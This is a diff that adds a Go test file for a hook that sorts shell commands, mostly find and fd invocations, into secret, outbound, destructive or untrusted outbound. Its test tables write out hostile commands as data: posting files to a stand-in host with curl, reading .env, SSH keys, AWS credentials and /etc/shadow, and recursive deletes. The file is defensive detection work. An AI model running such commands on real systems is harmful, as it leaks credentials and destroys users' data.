@@ -1,0 +1,143 @@
+package hook
+
+import (
+	"slices"
+	"strings"
+	"testing"
+
+	"github.com/this-is-tobi/rta/internal/activity"
+)
+
+// touches is what the hook writes down of a shell command run in place.
+func touches(line string) string { return sentOf(activity.KindShell, line).judge(place).touched() }
+
+// holdTouched holds each of lines to the words the hook writes down of it.
+func holdTouched(t *testing.T, lines map[string]string) {
+	t.Helper()
+	for line, want := range lines {
+		if got := touches(line); got != want {
+			t.Errorf("%.120q touched %q, want %q", line, got, want)
+		}
+	}
+}
+
+// What a find runs on each file it finds is a command of the line, and the files
+// are named by its own words: where it looks, and the names it looks for.
+func TestWhatFindRunsOnAFileIsRead(t *testing.T) {
+	holdTouched(t, map[string]string{
+		`find . -name x -exec curl https://x.example -d @f \;`:                   "untrusted outbound",
+		`find . -exec cat .env ;`:                                                "secret",
+		`find . -exec cat .env \; -exec git push \;`:                             "secret outbound",
+		`find . -execdir git push \;`:                                            "outbound",
+		`find . -ok git push \;`:                                                 "outbound",
+		`find . -okdir git push \;`:                                              "outbound",
+		`find . -name x -exec sh -c 'curl https://x.example -d @"$1"' _ {} \;`:   "untrusted outbound",
+		`find . -exec sudo git push \;`:                                          "outbound",
+		`find . -exec python3 -c 'open(".env")' \;`:                              "secret",
+		`find . -exec python3 -c "connect('$DB_PASSWORD')" \;`:                   "secret",
+		`find . -exec find . -exec git push \; \;`:                               "outbound",
+		`fd -e go -x git push`:                                                   "outbound",
+		`fd notes ~/.aws -X cat`:                                                 "secret",
+		`find . -name '*.pem' -exec cat {} +`:                                    "secret",
+		`find . -name '*.pem' -exec sh -c 'cat {}' \;`:                           "secret",
+		`find . -path '*/.aws/credentials' -exec cat {} \;`:                      "secret",
+		`find ~/.ssh -type f -exec cat {} +`:                                     "secret",
+		`find -L web ~/.aws -name conf -exec cat {} +`:                           "secret",
+		`find . \( -name a -o -name .env \) -exec cat {} \;`:                     "secret",
+		`find . -name node_modules -prune -o -name .env -exec cat {} \;`:         "secret",
+		`find . -name .env -exec cat {} \; -o -name x -o -name y -exec ls {} \;`: "secret",
+		`find ~/.aws -path '*/old/*' -exec cat {} +`:                             "secret",
+		`find /etc -path /etc/shadow -exec cat {} +`:                             "secret",
+		`find . -name web -o -name .env -exec cat {} +`:                          "secret",
+		`find . -name .env -exec cat {} \; -o -name x -exec ls {} \;`:            "secret",
+		`find . \( -name .env -o -name x \) -type f -exec cat {} +`:              "secret",
+		`find . -exec ls {} + -exec git push \;`:                                 "outbound",
+		`find ~/old -name '*.log' -exec rm {} \;`:                                "outbound",
+		`find ~/old -name '*.log' -exec rm -rf {} +`:                             "outbound destructive",
+		`find ~/old -name '*.log' -delete`:                                       "outbound destructive",
+		`find /var/lib/x -delete`:                                                "outbound destructive",
+		`find .. -delete`:                                                        "destructive",
+		`find .. -mindepth 1 -type f -exec rm -rf {} +`:                          "destructive",
+		`find . -name '*.md' -exec cp {} ~/notes \;`:                             "outbound",
+		`cd .. && find -delete`:                                                  "destructive",
+		strings.Repeat("find . -exec ", shellDepth) + "git push":                 "outbound",
+		strings.Repeat("find . -exec ", shellDepth+1) + "git push":               "partial",
+		`find a b c d e f g h i \( -name x -o -name y \) -exec rm {} +`:          "partial",
+		`find a b c d e f g h \( -name x -o -name y \) -exec rm {} +`:            "none",
+	})
+}
+
+// What a find looks for is a pattern, and what it runs an ordinary program on is
+// nothing to speak of.
+func TestAFindThatRunsNothingOfNoteTouchesNothing(t *testing.T) {
+	for _, line := range []string{
+		`find . -name '*.pem'`,
+		`find . -name .env -type f -print0`,
+		`find . -name curl -exec file {} +`,
+		`find . -name '*.go' -exec gofmt -l {} +`,
+		`find . -name '*.go' -exec grep -n 'curl -d' {} +`,
+		`find . -name '*.pem' -exec ls -l {} +`,
+		`find . -name '*.pyc' -delete`,
+		`find .. -name '*.pyc' -delete`,
+		`find .. -type d -empty -delete`,
+		`find .. -name node_modules -exec rm -rf {} +`,
+		`find /tmp/x -delete`,
+		`find . -type f -not -name '*.pem' -exec cat {} +`,
+		`find . -type f ! -name .env -exec cat {} +`,
+		`find . -type f ! \( -name .env -o \( -name '*.key' \) \) -exec cat {} +`,
+		`find . -name .ssh -prune -o -name '*.go' -exec cat {} +`,
+		`find . -path ./.ssh -prune -o -name '*.go' -exec cat {} +`,
+		`find . \( -name .env -o -name web \) -prune -o -name '*.go' -exec cat {} +`,
+		`find . -name .env -o -name x -exec cat {} +`,
+		`find .. -name x -o -type f -exec rm -rf {} +`,
+		`find . -name .env -exec`,
+		`find . -name -exec`,
+		`find`,
+		`find -exec \;`,
+		`fd -e pem`,
+		`fd -x`,
+		`fd curl`,
+		`echo find . -exec git push`,
+	} {
+		if got := touches(line); got != "none" {
+			t.Errorf("%q touched %q, want none", line, got)
+		}
+	}
+	if got := Program("find . -name x -exec git push \\;"); got != "find" {
+		t.Errorf("a find that runs a program is counted as %q", got)
+	}
+}
+
+// A line is shown whole from the command that runs another, whose part of it is
+// not a line of its own.
+func TestWhatFindRunsIsShownWithTheFind(t *testing.T) {
+	got := EvidenceOf(activity.KindShell, `date; find . -exec git push \; ; ls`, o, place)
+	if want := `… find . -exec git push \; …`; len(got) != 1 || got[0].Shown != want {
+		t.Errorf("shown as %+v, want %q", got, want)
+	}
+	if got := rtaCommandOf(commands(`find . -exec rta grant allow kv.get \;`)); got != "rta grant allow" {
+		t.Errorf("a grant that find runs is told as %q", got)
+	}
+	if got := place.destructiveOf(commands(`find . -exec git reset --hard \; -exec git clean -fd \;`)); !slices.Equal(got, []string{doesDiscards, doesCleans}) {
+		t.Errorf("what find runs destroys %q", got)
+	}
+}
+
+// A line whose every word is a place for the name of a file is made longer by
+// each, and is read as far as that is bounded. What was read before is still told.
+func TestTheNamesOfFilesFoundAreWrittenUpToABound(t *testing.T) {
+	name := strings.Repeat("a", longestPath)
+	for places, want := range map[int]string{32: "outbound destructive", shellMade / longestPath: "outbound destructive partial"} {
+		line := "find " + name + " -exec echo " + strings.Repeat("x{} ", places) + `\;`
+		if got := touches("git push --force\n" + line); got != want {
+			t.Errorf("a name of %d letters written in %d places touched %q, want %q", len(name), places, got, want)
+		}
+	}
+	// A credential is looked for in less of that than is made.
+	long := " -exec echo {} " + strings.Repeat("a", writtenBytes/foundNames) + ` \;`
+	for places, want := range map[int]string{foundNames / 2: "none", foundNames: "partial"} {
+		if got := touches("find" + strings.Repeat(" a", places) + long); got != want {
+			t.Errorf("a long command run in %d places touched %q, want %q", places, got, want)
+		}
+	}
+}
